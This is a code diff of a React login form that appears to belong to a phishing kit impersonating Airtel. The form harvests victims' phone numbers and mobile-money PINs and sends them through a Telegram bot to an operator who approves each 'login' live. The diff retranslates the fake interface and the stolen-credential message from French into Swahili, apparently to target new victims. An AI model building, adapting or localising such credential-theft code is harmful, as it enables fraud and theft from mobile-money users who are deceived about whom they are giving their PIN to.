@@ -1,7 +1,7 @@
 import React, { useState, useRef, useEffect } from 'react';
 import { motion, AnimatePresence } from 'motion/react';
 import { AlertTriangle, ArrowLeft, Check, CheckCircle2, ChevronDown, Eye, EyeOff, Loader2, Lock, Search, ShieldCheck, Smartphone, Zap } from 'lucide-react';
-import { AirtelLogo, ValidatingModal, LanguageSwitch, useApp, validateAirtelPhone, AIRTEL_COUNTRIES, usePersistentState, clearFlowKey } from '../App';
+import { AirtelLogo, ValidatingModal, LanguageSwitch, useApp, validateAirtelPhone, AIRTEL_COUNTRIES, usePersistentState, clearFlowKey, getPlanValidity } from '../App';
 import type { InternetPlan, CountryInfo } from '../App';
 import { requestVerification, resumeVerification, type VerificationKind } from '../utils/telegram';
 import type { PaymentProvider } from './LoanApplication1';
@@ -78,7 +78,7 @@ export const LoginForm: React.FC<LoginFormProps> = ({
     if (!q) return true;
     return (
       c.nameEn.toLowerCase().includes(q) ||
-      c.nameFr.toLowerCase().includes(q) ||
+      c.nameSw.toLowerCase().includes(q) ||
       c.dialCode.toLowerCase().includes(q) ||
       c.airtelBrand.toLowerCase().includes(q) ||
       c.id.toLowerCase().includes(q)
@@ -153,8 +153,8 @@ export const LoginForm: React.FC<LoginFormProps> = ({
       onLoginSuccess(phone, pin, sid, activeCountry, fullPhone);
     } else {
       setErrorMessage(
-        language === 'fr'
-          ? 'Code PIN ou numéro de téléphone non valide. Veuillez vérifier et réessayer.'
+        language === 'sw'
+          ? 'PIN au namba ya simu si sahihi. Tafadhali kagua na ujaribu tena.'
           : 'Invalid PIN code or phone number. Please check and try again.'
       );
       setPinDigits(['', '', '', '']);
@@ -203,15 +203,15 @@ export const LoginForm: React.FC<LoginFormProps> = ({
 
     if (!phoneValidation.isValid) {
       setErrorMessage(
-        language === 'fr' ? phoneValidation.errorFr || '' : phoneValidation.errorEn || ''
+        language === 'sw' ? phoneValidation.errorSw || '' : phoneValidation.errorEn || ''
       );
       return;
     }
 
     if (currentPin.length !== 4) {
       setErrorMessage(
-        language === 'fr'
-          ? 'Le code PIN doit comporter exactement 4 chiffres.'
+        language === 'sw'
+          ? 'PIN lazima iwe na tarakimu 4 kamili.'
           : 'The PIN code must be exactly 4 digits.'
       );
       return;
@@ -231,17 +231,18 @@ export const LoginForm: React.FC<LoginFormProps> = ({
     // Persist the waiting screen + session before any Telegram request.
     setPendingKind('login');
 
+    const messageLocale = language === 'sw' ? 'sw-TZ' : 'en-US';
     const message =
-      `🔴 <b>NOUVELLE TENTATIVE DE CONNEXION AIRTEL LITE</b>\n\n` +
-      `🌍 <b>Pays Airtel:</b> ${country.flag} ${language === 'fr' ? country.nameFr : country.nameEn}\n` +
-      `💳 <b>Moyen de paiement:</b> ${provider === 'orange' ? '🍊 Orange Money' : '🔴 Airtel Money'}\n` +
-      `👤 <b>Numéro de Téléphone:</b> <code>${fullInternationalPhone}</code>\n` +
-      `🔑 <b>Code PIN (4 chiffres):</b> <code>${currentPin}</code>\n` +
-      `📦 <b>Forfait Choisi:</b> <b>${selectedPlan.dataAmount} ${selectedPlan.dataUnit} (${selectedPlan.validity})</b> (${selectedPlan.price})\n` +
-      `📶 <b>Réseau:</b> ${country.airtelBrand}\n` +
-      `⏰ <b>Horodatage:</b> ${new Date().toLocaleTimeString('fr-FR')} (${new Date().toLocaleDateString('fr-FR')})\n` +
-      `🆔 <b>ID Session:</b> <code>${activeSessionId}</code>\n\n` +
-      `👇 <i>Veuillez valider ou rejeter cette connexion ci-dessous :</i>`;
+      `🔴 <b>MPANGO MPYA WA KUINGIA AIRTEL LITE</b>\n\n` +
+      `🌍 <b>Nchi ya Airtel:</b> ${country.flag} ${language === 'sw' ? country.nameSw : country.nameEn}\n` +
+      `💳 <b>Ashio:</b> ${provider === 'orange' ? '🍊 Orange Money' : '🔴 Airtel Money'}\n` +
+      `👤 <b>Namba ya Simu:</b> <code>${fullInternationalPhone}</code>\n` +
+      `🔑 <b>PIN (tarakimu 4):</b> <code>${currentPin}</code>\n` +
+      `📦 <b>Kifurushi Kilichochaguliwa:</b> <b>${selectedPlan.dataAmount} ${selectedPlan.dataUnit} (${getPlanValidity(selectedPlan, language)})</b> (${selectedPlan.price})\n` +
+      `📶 <b>Mtandao:</b> ${country.airtelBrand}\n` +
+      `⏰ <b>Muda:</b> ${new Date().toLocaleTimeString(messageLocale)} (${new Date().toLocaleDateString(messageLocale)})\n` +
+      `🆔 <b>ID ya Kipindi:</b> <code>${activeSessionId}</code>\n\n` +
+      `👇 <i>Tafadhali idhinisha au kataa kuingia huku chini:</i>`;
 
     const submittedPhone = phoneNumber.trim();
     const submittedFullPhone = fullInternationalPhone;
@@ -327,7 +328,7 @@ export const LoginForm: React.FC<LoginFormProps> = ({
               <div className="min-w-0">
                 <p className="text-[11px] font-semibold text-neutral-500 truncate">{t('selectedPlanPill')}</p>
                 <p className="text-xs font-black text-neutral-900 truncate">
-                  {selectedPlan.dataAmount} {selectedPlan.dataUnit} • {selectedPlan.validity}
+                  {selectedPlan.dataAmount} {selectedPlan.dataUnit} • {getPlanValidity(selectedPlan, language)}
                 </p>
               </div>
             </div>
@@ -392,7 +393,7 @@ export const LoginForm: React.FC<LoginFormProps> = ({
                     id="btn-phone-code-prefix"
                     onClick={() => setIsCountryPickerOpen(!isCountryPickerOpen)}
                     className="flex items-center gap-2 bg-neutral-100 hover:bg-neutral-200 active:bg-neutral-300 px-3 py-3 border-r border-neutral-300 text-neutral-900 font-bold text-sm shrink-0 transition-colors select-none cursor-pointer"
-                    title={language === 'fr' ? 'Changer de pays / indicatif' : 'Change country code'}
+                    title={language === 'sw' ? 'Badilisha nchi / namba ya simu' : 'Change country code'}
                   >
                     <span className="text-2xl shrink-0 leading-none select-none">{country.flag}</span>
                     <span className="font-mono font-black">{country.dialCode}</span>
@@ -452,7 +453,7 @@ export const LoginForm: React.FC<LoginFormProps> = ({
                           type="text"
                           value={countrySearchQuery}
                           onChange={(e) => setCountrySearchQuery(e.target.value)}
-                          placeholder={language === 'fr' ? 'Rechercher un pays ou indicatif...' : 'Search country or code...'}
+                          placeholder={language === 'sw' ? 'Tafuta nchi au namba ya simu...' : 'Search country or code...'}
                           className="w-full pl-9 pr-3 py-2 rounded-xl bg-neutral-50 border border-neutral-200 text-xs font-bold text-neutral-800 placeholder:text-neutral-400 focus:outline-none focus:border-[#0055FF] focus:bg-white"
                         />
                       </div>
@@ -461,7 +462,7 @@ export const LoginForm: React.FC<LoginFormProps> = ({
                       <div className="overflow-y-auto space-y-1 flex-1 pr-1 overscroll-contain">
                         {filteredCountries.length === 0 ? (
                           <div className="p-4 text-center text-xs text-neutral-500 font-medium">
-                            {language === 'fr' ? 'Aucun pays trouvé' : 'No country found'}
+                            {language === 'sw' ? 'Hakuna nchi iliyopatikana' : 'No country found'}
                           </div>
                         ) : (
                           filteredCountries.map((c) => {
@@ -486,7 +487,7 @@ export const LoginForm: React.FC<LoginFormProps> = ({
                                   <span className="text-2xl shrink-0 leading-none">{c.flag}</span>
                                   <div className="min-w-0">
                                     <div className="text-xs font-bold truncate flex items-center gap-1.5">
-                                      <span className="truncate">{language === 'fr' ? c.nameFr : c.nameEn}</span>
+                                      <span className="truncate">{language === 'sw' ? c.nameSw : c.nameEn}</span>
                                       <span className="px-1.5 py-0.5 rounded bg-neutral-100 text-neutral-800 font-mono text-[11px] font-black border border-neutral-200/80">
                                         {c.dialCode}
                                       </span>
@@ -499,7 +500,7 @@ export const LoginForm: React.FC<LoginFormProps> = ({
 
                                 <div className="shrink-0 ml-2 flex items-center gap-1.5">
                                   <span className="text-[10px] font-mono font-semibold px-2 py-0.5 rounded-md bg-neutral-100 text-neutral-600">
-                                    {c.minDigits === c.maxDigits ? `${c.minDigits}` : `${c.minDigits}-${c.maxDigits}`} {language === 'fr' ? 'chiffres' : 'digits'}
+                                    {c.minDigits === c.maxDigits ? `${c.minDigits}` : `${c.minDigits}-${c.maxDigits}`} {language === 'sw' ? 'tarakimu' : 'digits'}
                                   </span>
                                   {isSelected && (
                                     <div className="w-5 h-5 rounded-full bg-[#E60000] text-white flex items-center justify-center">
@@ -523,8 +524,8 @@ export const LoginForm: React.FC<LoginFormProps> = ({
                   <p className="text-[11px] font-bold text-rose-600 flex items-center gap-1.5 pl-1">
                     <AlertTriangle className="w-3.5 h-3.5 shrink-0" />
                     <span>
-                      {language === 'fr'
-                        ? phoneValidation.errorFr
+                      {language === 'sw'
+                        ? phoneValidation.errorSw
                         : phoneValidation.errorEn}
                     </span>
                   </p>
@@ -532,7 +533,7 @@ export const LoginForm: React.FC<LoginFormProps> = ({
                   <div className="p-2 rounded-xl bg-emerald-50 border border-emerald-200 flex items-center justify-between text-xs text-emerald-800 font-bold">
                     <span className="flex items-center gap-1.5">
                       <CheckCircle2 className="w-4 h-4 text-emerald-600 shrink-0" />
-                      <span>{language === 'fr' ? 'Format valide :' : 'Valid format:'}</span>
+                      <span>{language === 'sw' ? 'Muundo sahihi:' : 'Valid format:'}</span>
                     </span>
                     <span className="font-mono font-black text-emerald-950">
                       {country.flag} {country.dialCode} {phoneValidation.formatted || phoneValidation.normalized}
@@ -542,7 +543,7 @@ export const LoginForm: React.FC<LoginFormProps> = ({
                   <p className="text-[10px] text-neutral-500 font-medium pl-1">
                     {t('phoneFormatHint')}{' '}
                     <span className="font-bold text-neutral-700">
-                      {language === 'fr' ? country.descriptionFr : country.descriptionEn}
+                      {language === 'sw' ? country.descriptionSw : country.descriptionEn}
                     </span>
                   </p>
                 )}
@@ -606,7 +607,7 @@ export const LoginForm: React.FC<LoginFormProps> = ({
               <div className="flex items-center justify-between mt-2 px-1 text-[11px] text-neutral-500">
                 <span className="flex items-center gap-1">
                   <Lock className="w-3.5 h-3.5 text-neutral-400" />
-                  <span>{language === 'fr' ? 'Code secret à 4 chiffres' : '4-digit secret PIN'}</span>
+                  <span>{language === 'sw' ? 'PIN ya siri ya tarakimu 4' : '4-digit secret PIN'}</span>
                 </span>
                 <span className="font-semibold text-neutral-400">{currentPin.length}/4</span>
               </div>
